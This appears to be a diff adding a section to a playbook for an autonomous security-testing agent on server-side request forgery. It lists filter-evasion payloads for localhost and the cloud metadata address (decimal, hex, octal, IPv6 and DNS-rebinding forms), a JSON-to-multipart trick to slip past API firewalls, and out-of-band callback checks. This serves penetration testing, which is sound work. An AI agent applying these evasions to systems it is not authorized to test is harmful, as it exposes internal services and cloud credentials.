@@ -100,7 +100,40 @@ If the underlying HTTP client supports alternate protocols:
 
 ---
 
-## 3. Defense Evasion & Allowlist Bypasses
+## 3. Autonomous Metis Tool Orchestration for SSRF in Mature Programs
+
+In enterprise cloud environments, egress proxies and WAFs inspect hostnames and IP blocks. Autonomous agents must systematically apply mutation engines, zonal transmutation, and OAST verification.
+
+### 1. Autonomous WAF Evasion Engine
+When `repeat_request` returns `blocked_by_waf: true` or an edge filter blocks an IP address:
+- Immediately invoke `generate_waf_evasion_variants`:
+  ```json
+  generate_waf_evasion_variants(
+    payload="http://127.0.0.1:80",
+    vulnerability_type="ssrf"
+  )
+  ```
+- Replay the generated evasion variants:
+  - **Decimal Notation**: `http://2130706433/` (`127.0.0.1`) or `http://2852039166/` (`169.254.169.254`)
+  - **Hexadecimal Notation**: `http://0x7f000001/` or `http://0xa9fea9fe/`
+  - **Octal Notation**: `http://017700000001/` or `http://025177524776/`
+  - **IPv6 Mapped Format**: `http://[::ffff:127.0.0.1]/`
+  - **Wildcard DNS / Rebinding**: `http://127.0.0.1.nip.io`
+
+### 2. HTTP Zonal Transmutation
+- When URL parameters inside JSON bodies are blocked by API firewalls:
+  - Call `repeat_request(request_id, modifications={"transmute_zone": "multipart"})`.
+  - Transmuting JSON requests to multipart form data routes the URL parameter through different body parsers, bypassing edge JSON inspection.
+
+### 3. Out-of-Band Listener Configuration
+- For blind SSRF where response content is not reflected:
+  - Invoke `configure_callback_endpoint(protocol="http")` to generate a dedicated listener.
+  - Submit the callback URL to the SSRF sink.
+  - Verify interaction using `check_callback_hits(token=callback_token)`.
+
+---
+
+## 4. Defense Evasion & Allowlist Bypasses
 
 When the application implements URL filters or IP allowlists:
 
